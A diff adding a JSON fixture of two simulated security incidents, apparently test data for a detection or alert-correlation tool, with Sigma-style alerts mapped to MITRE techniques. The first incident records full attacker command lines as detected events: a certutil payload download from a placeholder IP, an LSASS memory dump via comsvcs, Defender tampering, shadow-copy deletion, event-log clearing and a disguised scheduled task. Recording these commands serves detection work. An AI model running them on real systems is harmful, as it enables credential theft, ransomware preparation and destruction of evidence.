@@ -1,0 +1,313 @@
+[
+  {
+    "id": "INC-20261203-001",
+    "host": "WS-FIN-07.corp.local",
+    "severity": "P1",
+    "score": 100,
+    "asset": {
+      "criticality": "high",
+      "role": "Finance workstation (payments)"
+    },
+    "start": "2026-12-03T09:14:06.000Z",
+    "end": "2026-12-03T09:42:12.000Z",
+    "users": [
+      "CORP\\a.weber"
+    ],
+    "tactics": [
+      "initial-access",
+      "execution",
+      "persistence",
+      "defense-evasion",
+      "credential-access",
+      "discovery",
+      "command-and-control",
+      "impact"
+    ],
+    "techniques": [
+      "T1003.001",
+      "T1027",
+      "T1033",
+      "T1053.005",
+      "T1059.001",
+      "T1070.001",
+      "T1087.002",
+      "T1105",
+      "T1204.002",
+      "T1218.011",
+      "T1490",
+      "T1562.001",
+      "T1566.001"
+    ],
+    "alerts": [
+      {
+        "time": "2026-12-03T09:14:06.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "Office Application Spawns Shell or Script Host",
+        "rule_file": "proc_creation_win_office_spawns_shell",
+        "level": "high",
+        "techniques": [
+          "T1566.001",
+          "T1204.002"
+        ],
+        "tactics": [
+          "initial-access",
+          "execution"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "command_line": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -nop -w hidden -enc JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQA",
+        "target": null,
+        "priority": 68
+      },
+      {
+        "time": "2026-12-03T09:14:06.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "PowerShell Encoded Command",
+        "rule_file": "proc_creation_win_powershell_encoded",
+        "level": "medium",
+        "techniques": [
+          "T1059.001",
+          "T1027"
+        ],
+        "tactics": [
+          "execution",
+          "defense-evasion"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "command_line": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -nop -w hidden -enc JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQA",
+        "target": null,
+        "priority": 45
+      },
+      {
+        "time": "2026-12-03T09:14:42.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "Certutil Used to Download a File",
+        "rule_file": "proc_creation_win_certutil_download",
+        "level": "high",
+        "techniques": [
+          "T1105"
+        ],
+        "tactics": [
+          "command-and-control"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\certutil.exe",
+        "command_line": "C:\\Windows\\System32\\certutil.exe -urlcache -split -f http://198.51.100.200/p.dat C:\\Users\\Public\\p.dll",
+        "target": null,
+        "priority": 68
+      },
+      {
+        "time": "2026-12-03T09:16:00.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "Account and Privileged Group Discovery",
+        "rule_file": "proc_creation_win_account_discovery",
+        "level": "low",
+        "techniques": [
+          "T1033",
+          "T1087.002"
+        ],
+        "tactics": [
+          "discovery"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\whoami.exe",
+        "command_line": "whoami /all",
+        "target": null,
+        "priority": 22
+      },
+      {
+        "time": "2026-12-03T09:16:30.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "Account and Privileged Group Discovery",
+        "rule_file": "proc_creation_win_account_discovery",
+        "level": "low",
+        "techniques": [
+          "T1033",
+          "T1087.002"
+        ],
+        "tactics": [
+          "discovery"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\net.exe",
+        "command_line": "net group \"domain admins\" /domain",
+        "target": null,
+        "priority": 22
+      },
+      {
+        "time": "2026-12-03T09:18:00.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "Scheduled Task Created From Command Line",
+        "rule_file": "proc_creation_win_schtasks_persistence",
+        "level": "medium",
+        "techniques": [
+          "T1053.005"
+        ],
+        "tactics": [
+          "persistence"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\schtasks.exe",
+        "command_line": "schtasks /create /tn \"OneDrive Sync Helper\" /tr \"rundll32 C:\\Users\\Public\\p.dll,Start\" /sc onlogon /rl highest",
+        "target": null,
+        "priority": 45
+      },
+      {
+        "time": "2026-12-03T09:22:00.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "LSASS Dump via comsvcs.dll MiniDump",
+        "rule_file": "proc_creation_win_comsvcs_minidump",
+        "level": "critical",
+        "techniques": [
+          "T1003.001",
+          "T1218.011"
+        ],
+        "tactics": [
+          "credential-access",
+          "defense-evasion"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\rundll32.exe",
+        "command_line": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 712 C:\\Users\\Public\\lsass.dmp full",
+        "target": null,
+        "priority": 90
+      },
+      {
+        "time": "2026-12-03T09:22:00.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "Suspicious Access to LSASS Memory",
+        "rule_file": "proc_access_win_lsass_access",
+        "level": "high",
+        "techniques": [
+          "T1003.001"
+        ],
+        "tactics": [
+          "credential-access"
+        ],
+        "user": null,
+        "image": "C:\\Windows\\System32\\rundll32.exe",
+        "command_line": null,
+        "target": "C:\\Windows\\System32\\lsass.exe",
+        "priority": 68
+      },
+      {
+        "time": "2026-12-03T09:30:00.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "Microsoft Defender Protection Disabled via PowerShell",
+        "rule_file": "proc_creation_win_defender_tampering",
+        "level": "high",
+        "techniques": [
+          "T1562.001"
+        ],
+        "tactics": [
+          "defense-evasion"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "command_line": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true -ExclusionPath C:\\Users\\Public",
+        "target": null,
+        "priority": 68
+      },
+      {
+        "time": "2026-12-03T09:41:00.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "Volume Shadow Copies Deleted",
+        "rule_file": "proc_creation_win_shadow_copy_deletion",
+        "level": "critical",
+        "techniques": [
+          "T1490"
+        ],
+        "tactics": [
+          "impact"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\vssadmin.exe",
+        "command_line": "vssadmin.exe delete shadows /all /quiet",
+        "target": null,
+        "priority": 90
+      },
+      {
+        "time": "2026-12-03T09:42:00.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "Windows Event Log Cleared With wevtutil",
+        "rule_file": "proc_creation_win_event_log_cleared",
+        "level": "high",
+        "techniques": [
+          "T1070.001"
+        ],
+        "tactics": [
+          "defense-evasion"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\wevtutil.exe",
+        "command_line": "wevtutil.exe cl Security",
+        "target": null,
+        "priority": 68
+      },
+      {
+        "time": "2026-12-03T09:42:12.000Z",
+        "host": "WS-FIN-07.corp.local",
+        "rule": "Windows Event Log Cleared With wevtutil",
+        "rule_file": "proc_creation_win_event_log_cleared",
+        "level": "high",
+        "techniques": [
+          "T1070.001"
+        ],
+        "tactics": [
+          "defense-evasion"
+        ],
+        "user": "CORP\\a.weber",
+        "image": "C:\\Windows\\System32\\wevtutil.exe",
+        "command_line": "wevtutil.exe cl System",
+        "target": null,
+        "priority": 68
+      }
+    ]
+  },
+  {
+    "id": "INC-20261203-002",
+    "host": "SRV-UPD-01.corp.local",
+    "severity": "P3",
+    "score": 41,
+    "asset": {
+      "criticality": "medium",
+      "role": "SCCM / update server"
+    },
+    "start": "2026-12-03T09:25:00.000Z",
+    "end": "2026-12-03T09:25:00.000Z",
+    "users": [
+      "NT AUTHORITY\\SYSTEM"
+    ],
+    "tactics": [
+      "execution",
+      "defense-evasion"
+    ],
+    "techniques": [
+      "T1027",
+      "T1059.001"
+    ],
+    "alerts": [
+      {
+        "time": "2026-12-03T09:25:00.000Z",
+        "host": "SRV-UPD-01.corp.local",
+        "rule": "PowerShell Encoded Command",
+        "rule_file": "proc_creation_win_powershell_encoded",
+        "level": "medium",
+        "techniques": [
+          "T1059.001",
+          "T1027"
+        ],
+        "tactics": [
+          "execution",
+          "defense-evasion"
+        ],
+        "user": "NT AUTHORITY\\SYSTEM",
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "command_line": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoLogo -NonInteractive -enc RwBlAHQALQBIAG8AdABGAGkAeAA=",
+        "target": null,
+        "priority": 36
+      }
+    ]
+  }
+]
